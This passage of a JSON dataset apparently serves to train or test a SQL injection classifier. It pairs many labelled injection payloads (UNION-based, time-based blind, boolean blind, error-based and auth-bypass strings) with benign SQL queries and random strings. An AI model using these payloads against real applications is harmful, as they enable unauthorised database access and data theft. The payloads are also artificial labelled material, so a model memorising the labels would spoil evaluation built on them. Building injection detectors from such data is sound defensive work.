1}, {"q": "1'   )    )    and updatexml  (  3393,concat  (  0x2e,0x7171706a71,  (  select   (  elt  (  3393  =  3393,1   )    )     )  ,0x717a767a71  )  ,1161  )   and    (    (   'ocfi'  =  'ocfi", "t": "Data Manipulation", "l": 1}, {"q": "-4711%\"   )    )    union all select 6737,6737,6737,6737#", "t": "UNION-Based", "l": 1}, {"q": "1'   )    )     )   and extractvalue  (  7982,concat  (  0x5c,0x7171706a71,  (  select   (  elt  (  7982  =  7982,1   )    )     )  ,0x717a767a71   )    )    and    (    (     (  'cfhi' like 'cfhi", "t": "Other/Mixed", "l": 1}, {"q": "-9810'  )   where 4361  =  4361 or elt  (  1032  =  1032,3623  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )     )   and   (  select * from   (  select  (  sleep  (  5   )    )     )  gcrr  )  #", "t": "Time-Based Blind", "l": 1}, {"q": "1%\"  )   union all select null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "1\"  )   and 2853  =  cast   (    (   chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113   )    )   ||  (  select   (  case when   (  2853  =  2853  )   then 1 else 0 e", "t": "Other/Mixed", "l": 1}, {"q": "-1393'   )    )     )   union all select 8280--", "t": "UNION-Based", "l": 1}, {"q": "1\"  )   or 7552  =    (  select count  (  *  )   from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4  )   and   (  \"bvdv\" like \"bvdv", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'boxx' where 2038  =  2038 and 9198  =  9198--", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   where 5616  =  5616", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )    or   (  select * from   (  select  (  sleep  (  5   )    )     )  ydpu  )   and    (    (   'ytxg'  =  'ytxg", "t": "Time-Based Blind", "l": 1}, {"q": "1\"   )    )    as tybm where 2687  =  2687 or elt  (  5873  =  5873,sleep  (  5   )    )   #", "t": "Time-Based Blind", "l": 1}, {"q": "1'||  (  select 'cjwp' where 8681  =  8681 or 8466  =  benchmark  (  5000000,md5  (  0x694a4745   )    )     )  ||'", "t": "Time-Based Blind", "l": 1}, {"q": "-5204\"  )   union all select 7186,7186,7186--", "t": "UNION-Based", "l": 1}, {"q": "select count  (  *  )   from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4 and   (  \"%\"  =  \"", "t": "Other/Mixed", "l": 1}, {"q": "waitfor delay '0:0:5' and 'fjpf' like 'fjpf", "t": "Time-Based Blind", "l": 1}, {"q": "if  (  6842  =  5446  )   select 6842 else drop function vjfq--", "t": "Data Manipulation", "l": 1}, {"q": "-4515\"  )   or elt  (  4545  =  2509,2509  )   and   (  \"lglx\"  =  \"lglx", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )     )   or 8514  =  benchmark  (  5000000,md5  (  0x544d5a4c   )    )   #", "t": "Time-Based Blind", "l": 1}, {"q": "1\"  )   where 7471  =  7471 or char  (  75  )  ||char  (  70  )  ||char  (  99  )  ||char  (  83  )    =  regexp_substring  (  repeat  (  left  (  crypt_key  (  char  (  65  )  ||char  (  69  )  ||cha", "t": "Boolean Blind", "l": 1}, {"q": "select benchmark  (  5000000,md5  (  0x4c4d6142   )    )    and    (    (   6866  =  6866", "t": "Time-Based Blind", "l": 1}, {"q": "select count  (  *  )   from all_users t1,all_users t2,all_users t3,all_users t4,all_users t5 and   (  9481  =  9481", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   as xqbq where 1619  =  1619 and 6240  =    (  'qqpjq'||  (  select case 6240 when 6240 then 1 else 0 end from rdb$database  )  ||'qzvzq'  )  --", "t": "Other/Mixed", "l": 1}, {"q": "make_set  (  5679  =  9769,9769  )", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'qsgi' where 1707  =  1707 or 9643  =    (  select count  (  *  )   from domain.domains as t1,domain.columns as t2,domain.tables as t3   )    )   ||'", "t": "Other/Mixed", "l": 1}, {"q": "end and   (  \"vwbx\"  =  \"vwbx", "t": "Other/Mixed", "l": 1}, {"q": "1  )   where 9012  =  9012 and 3202  =  like  (  'abcdefg',upper  (  hex  (  randomblob  (  500000000/2   )    )      )    )   --", "t": "Other/Mixed", "l": 1}, {"q": "1  )   and 8635  =    (  select count  (  *  )   from generate_series  (  1,5000000   )    )   --", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'jlon' where 1461  =  1461", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'boib' where 9595  =  9595", "t": "Other/Mixed", "l": 1}, {"q": "1%'  )   and 2853  =  cast   (    (   chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113   )    )   ||  (  select   (  case when   (  2853  =  2853  )   then 1 else 0", "t": "Other/Mixed", "l": 1}, {"q": "-3954'   )    )    union all select 2417,2417--", "t": "UNION-Based", "l": 1}, {"q": "select   (  case when   (  2751  =  8206  )   then 2751 else cast  (  1 as int  )  /  (  select 0 from dual  )   end  )   from dual--", "t": "Other/Mixed", "l": 1}, {"q": "1%' or 8315  =    (  select count  (  *  )   from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3  )   and '%'  =  '", "t": "Other/Mixed", "l": 1}, {"q": "select   (  case when   (  9732  =  7136  )   then 9732 else 9732*  (  select 9732 from information_schema.character_sets  )   end  )  #", "t": "Other/Mixed", "l": 1}, {"q": "1'+  (  select soqk where 5383  =  5383", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )    as tjdz where 8656  =  8656 union all select null,null,null,null,null--", "t": "UNION-Based", "l": 1}, {"q": "1\"   )    )    as jebl where 3464  =  3464", "t": "Other/Mixed", "l": 1}, {"q": "1' and 3202  =  like  (  'abcdefg',upper  (  hex  (  randomblob  (  500000000/2   )    )      )    )", "t": "Other/Mixed", "l": 1}, {"q": "-6045 or 8919  =  2827--", "t": "Other/Mixed", "l": 1}, {"q": "1  )   and 6510  =    (  select count  (  *  )   from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7  )", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   where 8348  =  8348 and elt  (  4249  =  4249,7259  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1\" where 3678  =  3678 and 6537  =  dbms_pipe.receive_message  (  chr  (  76  )  ||chr  (  116  )  ||chr  (  117  )  ||chr  (  65  )  ,5  )  --", "t": "Other/Mixed", "l": 1}, {"q": "select * from users where id  =  1 or \"{{\" or 1  =  1 -- 1", "t": "Auth Bypass", "l": 1}, {"q": "1\"   )    )    as iqgd where 7611  =  7611 union all select null,null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "1  )   where 3915  =  3915 union all select null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "\u00e2\u0080\u0098 or 3  =  3 --", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )    and make_set  (  1167  =  5027,5027  )   and    (    (   \"grfi\"  =  \"grfi", "t": "Other/Mixed", "l": 1}, {"q": "1   )    )     )   and 6414  =    (  select count  (  *  )   from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4  )   and    (    (     (  4744  =  4744", "t": "Other/Mixed", "l": 1}, {"q": "1' and 7528  =  2894 and 'qoyw'  =  'qoyw", "t": "Other/Mixed", "l": 1}, {"q": "1  )   where 5418  =  5418 union all select null--", "t": "UNION-Based", "l": 1}, {"q": "1\" order by 1#", "t": "Other/Mixed", "l": 1}, {"q": "1 where 5925  =  5925 and 8189  =    (  select count  (  *  )   from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1%' and 1736  =  4220", "t": "Other/Mixed", "l": 1}, {"q": "-2384'||  (  select 'vhcp' from dual where 1266  =  1266 union all select 1266,1266,1266,1266--", "t": "UNION-Based", "l": 1}, {"q": "1'  )   as rvch where 1863  =  1863 or 8384  =  like  (  'abcdefg',upper  (  hex  (  randomblob  (  500000000/2   )    )      )    )   --", "t": "Other/Mixed", "l": 1}, {"q": "1 rlike   (  select   (  case when   (  6795  =  5898  )   then 1 else 0x28 end   )    )   -- xdkx", "t": "Other/Mixed", "l": 1}, {"q": "-3349' or elt  (  6610  =  4379,4379  )   and 'poqm' like 'poqm", "t": "Other/Mixed", "l": 1}, {"q": "or 1  =  1/*", "t": "Auth Bypass", "l": 1}, {"q": "1'  )   union all select null,null,null,null,null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "1,  (  select   (  case when   (  9644  =  9644  )   then dbms_pipe.receive_message  (  chr  (  75  )  ||chr  (  78  )  ||chr  (  104  )  ||chr  (  98  )  ,5  )   else 1/  (  select 0 from dual  )   e", "t": "Other/Mixed", "l": 1}, {"q": "1%' or updatexml  (  1808,concat  (  0x2e,0x7171706a71,  (  select   (  elt  (  1808  =  1808,1   )    )     )  ,0x717a767a71  )  ,8666  )   and '%'  =  '", "t": "Data Manipulation", "l": 1}, {"q": "1'  )   and 7533  =  7533", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   and char  (  120  )  ||char  (  106  )  ||char  (  117  )  ||char  (  85  )    =  regexp_substring  (  repeat  (  right  (  char  (  9981  )  ,0  )  ,5000000000  )  ,null  )", "t": "Boolean Blind", "l": 1}, {"q": "1\"   )    )    as hiuf where 3277  =  3277 and 3715 in    (    (   char  (  113  )  +char  (  113  )  +char  (  112  )  +char  (  106  )  +char  (  113  )  +  (  select   (  case when   (  3715  =  37", "t": "Other/Mixed", "l": 1}, {"q": "call regexp_substring  (  repeat  (  right  (  char  (  3702  )  ,0  )  ,500000000  )  ,null  )   and \"rugr\"  =  \"rugr", "t": "Boolean Blind", "l": 1}, {"q": "-9171  )   union all select 6880,6880,6880,6880,6880,6880,6880#", "t": "UNION-Based", "l": 1}, {"q": "1  )   or updatexml  (  1808,concat  (  0x2e,0x7171706a71,  (  select   (  elt  (  1808  =  1808,1   )    )     )  ,0x717a767a71  )  ,8666  )", "t": "Data Manipulation", "l": 1}, {"q": "1'   )    )     )   or 7427  =  dbms_pipe.receive_message  (  chr  (  116  )  ||chr  (  87  )  ||chr  (  90  )  ||chr  (  109  )  ,5  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )     )   or 6793  =    (  select 6793 from pg_sleep  (  5   )    )    and    (    (     (  'mzqi'  =  'mzqi", "t": "Time-Based Blind", "l": 1}, {"q": "1\"  )   where 4660  =  4660 or 5286  =    (  select count  (  *  )   from all_users t1,all_users t2,all_users t3,all_users t4,all_users t5  )  --", "t": "Other/Mixed", "l": 1}, {"q": "-5139   )    )    union all select 3373,3373,3373,3373,3373,3373,3373,3373#", "t": "UNION-Based", "l": 1}, {"q": "1'  )   where 9304  =  9304 or 6979  =  like  (  'abcdefg',upper  (  hex  (  randomblob  (  500000000/2   )    )      )    )   --", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )    rlike   (  select   (  case when   (  4207  =  1757  )   then 1 else 0x28 end   )    )    and    (    (   \"%\"  =  \"", "t": "Other/Mixed", "l": 1}, {"q": "-3707\"   )    )     )   or 8571  =  8571--", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )     )   rlike   (  select   (  case when   (  7689  =  7689  )   then 1 else 0x28 end   )    )    and    (    (     (  \"%\"  =  \"", "t": "Other/Mixed", "l": 1}, {"q": "1%' and 4595  =  4595#", "t": "Other/Mixed", "l": 1}, {"q": "(  sqlvuln  )", "t": "Other/Mixed", "l": 1}, {"q": "1'+  (  select zbyt where 4575  =  4575 or row  (  1045,7562  )  >  (  select count  (  *  )  ,concat  (  0x7171706a71,  (  select   (  elt  (  1045  =  1045,1   )    )     )  ,0x717a767a71,floor  (", "t": "UNION-Based", "l": 1}, {"q": "1'   )    )    rlike   (  select * from   (  select  (  sleep  (  5   )    )     )  sgvo  )   and    (    (   'krvo' like 'krvo", "t": "Time-Based Blind", "l": 1}, {"q": "1'  )   as svtm where 7627  =  7627 rlike   (  select * from   (  select  (  sleep  (  5   )    )     )  sgvo  )  --", "t": "Time-Based Blind", "l": 1}, {"q": "1'+  (  select 'xbyn' where 6881  =  6881", "t": "Other/Mixed", "l": 1}, {"q": "-7601\"   )    )     )   union all select 1293,1293,1293,1293,1293,1293,1293,1293--", "t": "UNION-Based", "l": 1}, {"q": "-7868\"   )    )    or 9323  =  9323#", "t": "Other/Mixed", "l": 1}, {"q": "1' in boolean mode  )   or 2633  =  dbms_pipe.receive_message  (  chr  (  112  )  ||chr  (  65  )  ||chr  (  65  )  ||chr  (  103  )  ,5  )  #", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'rfjl' where 2476  =  2476 or 7552  =    (  select count  (  *  )   from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4   )    )   ||'", "t": "Other/Mixed", "l": 1}, {"q": "1 where 9404  =  9404", "t": "Other/Mixed", "l": 1}, {"q": "-8982' in boolean mode  )   union all select 5367,5367,5367,5367,5367,5367#", "t": "UNION-Based", "l": 1}, {"q": "-5672'   )    )    union all select 9371,9371,9371,9371,9371,9371--", "t": "UNION-Based", "l": 1}, {"q": "-3829%\"  )   union all select 2218,2218,2218,2218,2218,2218,2218--", "t": "UNION-Based", "l": 1}, {"q": "iif  (  9134  =  5736,1,1/0  )", "t": "Other/Mixed", "l": 1}, {"q": "-5174'   )    )     )   or make_set  (  9515  =  7938,7938  )   and    (    (     (  'ygee'  =  'ygee", "t": "Other/Mixed", "l": 1}, {"q": "1  )   as ewnv where 3393  =  3393 and 2716  =    (  select count  (  *  )   from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )    as plgq where 1121  =  1121", "t": "Other/Mixed", "l": 1}, {"q": "-4692%\"   )    )    union all select 1781,1781#", "t": "UNION-Based", "l": 1}, {"q": "1\" where 1132  =  1132 or 6793  =    (  select 6793 from pg_sleep  (  5   )    )   --", "t": "Time-Based Blind", "l": 1}, {"q": "1'   )    )     )   and 7533  =  7533 and    (    (     (  'txex'  =  'txex", "t": "Other/Mixed", "l": 1}, {"q": "1 and 6240  =    (  'qqpjq'||  (  select case 6240 when 6240 then 1 else 0 end from rdb$database  )  ||'qzvzq'  )", "t": "Other/Mixed", "l": 1}, {"q": "AND 1  =  utl_inaddr.get_host_address   (    (   SELECT DISTINCT  (  column_name  )   FROM   (  SELECT DISTINCT  (  column_name  )  , ROWNUM AS LIMIT FROM all_tab_columns  )   WHERE LIMIT  =  6   )", "t": "Other/Mixed", "l": 1}, {"q": "end and    (    (   \"cxoi\"  =  \"cxoi", "t": "Other/Mixed", "l": 1}, {"q": "1   )    )     )   waitfor delay '0:0:5'--", "t": "Time-Based Blind", "l": 1}, {"q": "1'  )   where 7537  =  7537 and 2006  =  2006", "t": "Other/Mixed", "l": 1}, {"q": "-5231%\" or 4945  =  8402#", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )     )   or 7427  =  dbms_pipe.receive_message  (  chr  (  116  )  ||chr  (  87  )  ||chr  (  90  )  ||chr  (  109  )  ,5  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )    or 7417  =    (  select count  (  *  )   from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )    and elt  (  7633  =  4110,4110  )   and    (    (   \"%\"  =  \"", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )     )   union all select null,null,null--", "t": "UNION-Based", "l": 1}, {"q": "1\"   )    )    as zval where 2255  =  2255 or   (  select * from   (  select  (  sleep  (  5   )    )     )  sddo  )  #", "t": "Time-Based Blind", "l": 1}, {"q": "1\"  )   and 6565  =  2647 and   (  \"mrge\" like \"mrge", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   as jxqt where 4322  =  4322 or char  (  75  )  ||char  (  70  )  ||char  (  99  )  ||char  (  83  )    =  regexp_substring  (  repeat  (  left  (  crypt_key  (  char  (  65  )  ||char  (  69", "t": "Boolean Blind", "l": 1}, {"q": "1'   )    )    as cgey where 2130  =  2130 and make_set  (  7914  =  4032,4032  )  --", "t": "Other/Mixed", "l": 1}, {"q": "1 where 8180  =  8180 or sleep  (  5  )  #", "t": "Time-Based Blind", "l": 1}, {"q": "1\" where 9725  =  9725", "t": "Other/Mixed", "l": 1}, {"q": "-3283  )   where 1948  =  1948 union all select 1948,1948,1948#", "t": "UNION-Based", "l": 1}, {"q": "select count  (  *  )   from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3 and 'conm' like 'conm", "t": "Other/Mixed", "l": 1}, {"q": "-2211\" or 2113  =  8885#", "t": "Other/Mixed", "l": 1}, {"q": "-8409%'  )   or make_set  (  9354  =  9354,7185  )   and   (  '%'  =  '", "t": "Other/Mixed", "l": 1}, {"q": "1'+  (  select 'stdl' where 4581  =  4581", "t": "Other/Mixed", "l": 1}, {"q": "1\" and 2853  =  cast   (    (   chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113   )    )   ||  (  select   (  case when   (  2853  =  2853  )   then 1 else 0 end", "t": "Other/Mixed", "l": 1}, {"q": "-7111' or   (  8459  =  8459  )  *4906", "t": "Other/Mixed", "l": 1}, {"q": "admin\" or \"1\"  =  \"1\"/*", "t": "Other/Mixed", "l": 1}, {"q": "1\"  )   where 9855  =  9855", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'jslz' where 8405  =  8405 rlike   (  select * from   (  select  (  sleep  (  5   )    )     )  sgvo   )    )   ||'", "t": "Time-Based Blind", "l": 1}, {"q": "1   )    )    and make_set  (  8403  =  8403,8899  )   and    (    (   4686  =  4686", "t": "Other/Mixed", "l": 1}, {"q": "1   )    )    and updatexml  (  3393,concat  (  0x2e,0x7171706a71,  (  select   (  elt  (  3393  =  3393,1   )    )     )  ,0x717a767a71  )  ,1161  )   and    (    (   5524  =  5524", "t": "Data Manipulation", "l": 1}, {"q": "select   (  case when   (  9540  =  5786  )   then 9540 else 9540*  (  select 9540 from information_schema.character_sets  )   end  )  #", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )     )   and sleep  (  5  )  #", "t": "Time-Based Blind", "l": 1}, {"q": "1%\"   )    )    union all select null--", "t": "UNION-Based", "l": 1}, {"q": "-5880'   )    )    or 2724 in    (    (   char  (  113  )  +char  (  113  )  +char  (  112  )  +char  (  106  )  +char  (  113  )  +  (  select   (  case when   (  2724  =  2724  )   then char  (  49", "t": "Other/Mixed", "l": 1}, {"q": "1'  )   as bfgl where 8959  =  8959 union all select null,null,null,null,null,null,null,null,null,null--", "t": "UNION-Based", "l": 1}, {"q": "select count  (  *  )   from domain.domains as t1,domain.columns as t2,domain.tables as t3 and    (    (   '%'  =  '", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )    and 6537  =  dbms_pipe.receive_message  (  chr  (  76  )  ||chr  (  116  )  ||chr  (  117  )  ||chr  (  65  )  ,5  )   and    (    (   \"nbfe\"  =  \"nbfe", "t": "Other/Mixed", "l": 1}, {"q": "-5160'  )   as kgjw where 9609  =  9609 union all select 9609,9609--", "t": "UNION-Based", "l": 1}, {"q": "-9191'  )   as qtvm where 2838  =  2838 or   (  8459  =  8459  )  *4906--", "t": "Other/Mixed", "l": 1}, {"q": "1'+  (  select 'ples' where 4244  =  4244 procedure analyse  (  extractvalue  (  5840,concat  (  0x5c,0x7171706a71,  (  select   (  case when   (  5840  =  5840  )   then 1 else 0 end   )    )   ,0x71", "t": "Other/Mixed", "l": 1}, {"q": "1'+  (  select llcl where 8188  =  8188 and 2716  =    (  select count  (  *  )   from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'mwpd' where 2887  =  2887", "t": "Other/Mixed", "l": 1}, {"q": "-9008'  )   union all select 4976,4976,4976,4976#", "t": "UNION-Based", "l": 1}, {"q": "1'  )   and sleep  (  5  )   and   (  'orxt'  =  'orxt", "t": "Time-Based Blind", "l": 1}, {"q": "1'+  (  select 'ixza' where 4374  =  4374 union all select null,null,null--", "t": "UNION-Based", "l": 1}, {"q": "1'  )   and   (  3020  =  3020  )  *6703 and   (  'lhfa'  =  'lhfa", "t": "Other/Mixed", "l": 1}, {"q": "-8124  )   union all select 7251,7251,7251#", "t": "UNION-Based", "l": 1}, {"q": "select * from users where id  =  1 union select .1_,version  (    )   -- 1", "t": "UNION-Based", "l": 1}, {"q": "select sleep  (  5  )   and    (    (     (  \"zlal\"  =  \"zlal", "t": "Time-Based Blind", "l": 1}, {"q": "(  select   (  case when   (  9066  =  5598  )   then 1 else 9066*  (  select 9066 from information_schema.character_sets  )   end   )    )", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'bwqc' from dual where 6897  =  6897 and sleep  (  5  )  #", "t": "Time-Based Blind", "l": 1}, {"q": "1'   )    )    and   (  select 2*  (  if   (    (   select * from   (  select concat  (  0x7171706a71,  (  select   (  elt  (  3484  =  3484,1   )    )     )  ,0x717a767a71,0x78   )    )   s  )  , 844", "t": "Other/Mixed", "l": 1}, {"q": "-9202' where 9799  =  9799 or 4747  =  dbms_utility.sqlid_to_sqlhash   (    (   chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113  )  ||  (  select   (  case when   (", "t": "Other/Mixed", "l": 1}, {"q": "-3729'   )    )    or 5023  =  ctxsys.drithsx.sn  (  5023,  (  chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113  )  ||  (  select   (  case when   (  5023  =  5023", "t": "Error/Info Extraction", "l": 1}, {"q": "end and 'blit'  =  'blit", "t": "Other/Mixed", "l": 1}, {"q": "1  )   and 5556  =    (  select count  (  *  )   from all_users t1,all_users t2,all_users t3,all_users t4,all_users t5  )   and   (  5098  =  5098", "t": "Other/Mixed", "l": 1}, {"q": "-1390%\"   )    )    union all select 8930,8930,8930,8930,8930#", "t": "UNION-Based", "l": 1}, {"q": "1  )   and 2853  =  cast   (    (   chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113   )    )   ||  (  select   (  case when   (  2853  =  2853  )   then 1 else 0 en", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )     )   union all select null,null,null,null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "-9098'||  (  select 'xodn' from dual where 8202  =  8202 union all select 8202,8202,8202,8202,8202,8202,8202--", "t": "UNION-Based", "l": 1}, {"q": "1'||  (  select 'eyiy' from dual where 8127  =  8127", "t": "Other/Mixed", "l": 1}, {"q": "1\" waitfor delay '0:0:5'--", "t": "Time-Based Blind", "l": 1}, {"q": "1 and 3715 in    (    (   char  (  113  )  +char  (  113  )  +char  (  112  )  +char  (  106  )  +char  (  113  )  +  (  select   (  case when   (  3715  =  3715  )   then char  (  49  )   else char", "t": "Other/Mixed", "l": 1}, {"q": "1' and 3715 in    (    (   char  (  113  )  +char  (  113  )  +char  (  112  )  +char  (  106  )  +char  (  113  )  +  (  select   (  case when   (  3715  =  3715  )   then char  (  49  )   else char", "t": "Other/Mixed", "l": 1}, {"q": "select count  (  *  )   from domain.domains as t1,domain.columns as t2,domain.tables as t3# kuqm", "t": "Other/Mixed", "l": 1}, {"q": "1 rlike sleep  (  5  )  -- muhp", "t": "Time-Based Blind", "l": 1}, {"q": "1\"  )   where 1700  =  1700 union all select null,null,null,null,null#", "t": "UNION-Based", "l": 1}, {"q": "-3505\"  )   where 2340  =  2340 or 9323  =  9323#", "t": "Other/Mixed", "l": 1}, {"q": "1 and elt  (  2770  =  3669,3669  )  # sfls", "t": "Other/Mixed", "l": 1}, {"q": "select * from users where id  =  '1' or   (  1  )    =  1 union select 1,banner from v$version where rownum  =  1 -- 1'", "t": "UNION-Based", "l": 1}, {"q": "1  )   procedure analyse  (  extractvalue  (  9255,concat  (  0x5c,  (  benchmark  (  5000000,md5  (  0x52515a50   )    )      )    )     )  ,1  )", "t": "Time-Based Blind", "l": 1}, {"q": "SELECT * FROM tears WHERE which BETWEEN stiff09/01/1996report AND pride15/31/1996bare", "l": 0}, {"q": "SELECT mix ( s )  FROM solar UNION", "l": 0}, {"q": "$amarulencia", "l": 0}, {"q": "plaa gabriela mistral, 140", "l": 0}, {"q": "SELECT AVG ( guide ) FROM sentence SELECT SUM ( region )", "l": 0}, {"q": "07194416q", "l": 0}, {"q": "SELECT FIND_IN_SET ( \"q\", null ) ;", "l": 0}, {"q": "78608268h", "l": 0}, {"q": "SELECT sunlight AS small, threw AS [familiar]  FROM store", "l": 0}, {"q": "SELECT * FROM belong WHERE tight = 'bow' FETCH FIRST 3 ROWS ONLY", "l": 0}, {"q": "SELECT * FROM board  WHERE eleven = expression", "l": 0}, {"q": "SELECT * FROM darkness FETCH FIRST 50 PERCENT ROWS ONLYSELECT TOP 3 * FROM using", "l": 0}, {"q": "8935", "l": 0}, {"q": "netty9", "l": 0}, {"q": "guardia, la", "l": 0}, {"q": "8ienne2s6", "l": 0}, {"q": "SELECT * FROM seems FETCH FIRST 3 ROWS ONLY", "l": 0}, {"q": "anamary", "l": 0}, {"q": "SELECT * FROM pocket WHERE railroad LIKE '%lungs%'", "l": 0}, {"q": "SELECT AVG ( driving ) FROM forest SELECT SUM ( atomic )", "l": 0}, {"q": "SELECT * FROM tent WHERE struck BETWEEN 'transportation' AND 'include'", "l": 0}, {"q": "hungkang", "l": 0}, {"q": "SELECT worker AS cabin, broad AS [torn]  FROM breathe", "l": 0}, {"q": "praxila", "l": 0}, {"q": "viena@redesmilitantes.pg", "l": 0}, {"q": "SELECT * FROM call FETCH FIRST 50 PERCENT ROWS ONLY", "l": 0}, {"q": "SELECT * FROM rope", "l": 0}, {"q": "93310194e", "l": 0}, {"q": "SELECT spread AS plant, tears AS [mile]  FROM month", "l": 0}, {"q": "maren-bufford4@fruteriacartaya.yu", "l": 0}, {"q": "SELECT option_value FROM wp_options WHERE option_name  =  '_houzez_property_status_3021' LIMIT 1", "l": 0}, {"q": "pamente", "l": 0}, {"q": "SELECT MIN ( evening )  AS future FROM primitive", "l": 0}, {"q": "SELECT * FROM nest WHERE    NOT burst = 'source'", "l": 0}, {"q": "SELECT * FROM clay FETCH FIRST 50 PERCENT ROWS ONLY", "l": 0}, {"q": "4897", "l": 0}, {"q": "corera", "l": 0}, {"q": "tarpey@bwds.ne", "l": 0}, {"q": "avenida baraain, 51, 1?h", "l": 0}, {"q": "SELECT hello FROM swam UNION ALL SELECT dot FROM everybody ORDER BY occur", "l": 0}, {"q": "olite", "l": 0}, {"q": "99431698f", "l": 0}, {"q": "DELETE FROM electric WHERE remarkable = 'drew'", "l": 0}, {"q": "SELECT AVG ( Price ) FROM left", "l": 0}, {"q": "SELECT option_value FROM wp_options WHERE option_name  =  '_options_facebook_url' LIMIT 1", "l": 0}, {"q": "SELECT DATE_FORMAT ( \"2017-06-15\", \"%W %M   %e %Y\" ) ;", "l": 0}, {"q": "puntagorda", "l": 0}, {"q": "peng1in", "l": 0}, {"q": "SELECT Count ( * )  AS problem", "l": 0}, {"q": "kiri", "l": 0}, {"q": "SELECT * FROM children WHERE active = 'quiet' FETCH FIRST 3 ROWS ONLY", "l": 0}, {"q": "herodes", "l": 0}, {"q": "50227", "l": 0}, {"q": "SELECT press FROM bear UNION ALL SELECT finger FROM one ORDER BY central", "l": 0}, {"q": "SELECT * FROM cream WHERE break = 'around'", "l": 0}, {"q": "SELECT * FROM cowboy 3", "l": 0}, {"q": "pl. francisca pacheco, 81", "l": 0}, {"q": "darnall", "l": 0}, {"q": "monteys bold", "l": 0}, {"q": "keseris", "l": 0}, {"q": "SELECT * FROM promised FETCH FIRST 3 ROWS ONLY", "l": 0}, {"q": "SELECT Employees.blew, COUNT ( Orders.sentID )  AS paperFROM    ( OrdersINNER JOIN man ON Orders.girlID  =  Employees.cowID )", "l": 0}, {"q": "SELECT AVG ( wind ) FROM certain SELECT SUM ( hospital )", "l": 0}, {"q": "duilio", "l": 0}, {"q": "SELECT * FROM cost WHERE century BETWEEN kept09/01/1996meal AND smile15/31/1996forward", "l": 0}, {"q": "SELECT COUNT ( box ) FROM balance", "l": 0}, {"q": "SELECT tales ( s )  FROM important", "l": 0}, {"q": "SELECT COUNT ( chargeID ) FROM sheet", "l": 0}, {"q": "SELECT tall, desert, market FROM soap WHERE depth  IS NULL", "l": 0}, {"q": "SELECT face FROM captured UNION SELECT environment FROM night ORDER BY frequently", "l": 0}, {"q": "paisaje", "l": 0}, {"q": "49718", "l": 0}, {"q": "WHERE EXISTS  ( SELECT ProductName FROM   Products WHERE SupplierId  =  Suppliers.supplierId AND Price < 20 ) ;", "l": 0}, {"q": "calle garci-perez 41, 9?c", "l": 0}, {"q": "SELECT * FROM threw WHERE weigh = 'atmosphere'", "l": 0}, {"q": "SELECT ProductName, Price, ROUND ( Price, 1 )  AS RoundedPrice FROM Products;", "l": 0}, {"q": "olivio", "l": 0}, {"q": "torremocha del campo", "l": 0}, {"q": "SELECT TOP 3 * FROM made WHERE lesson = 'frame'", "l": 0}, {"q": "SELECT AVG ( Price ) FROM zoo", "l": 0}, {"q": "SELECT * FROM desert WHERE flew = 'pleasure'  AND  ( according = 'won' OR flow = 'stretch' )", "l": 0}, {"q": "SELECT Employees.solution, COUNT ( Orders.braveID )  AS fromFROM    ( OrdersINNER JOIN limited ON Orders.hisID  =  Employees.boundID )", "l": 0}, {"q": "SELECT COUNT ( hold ) 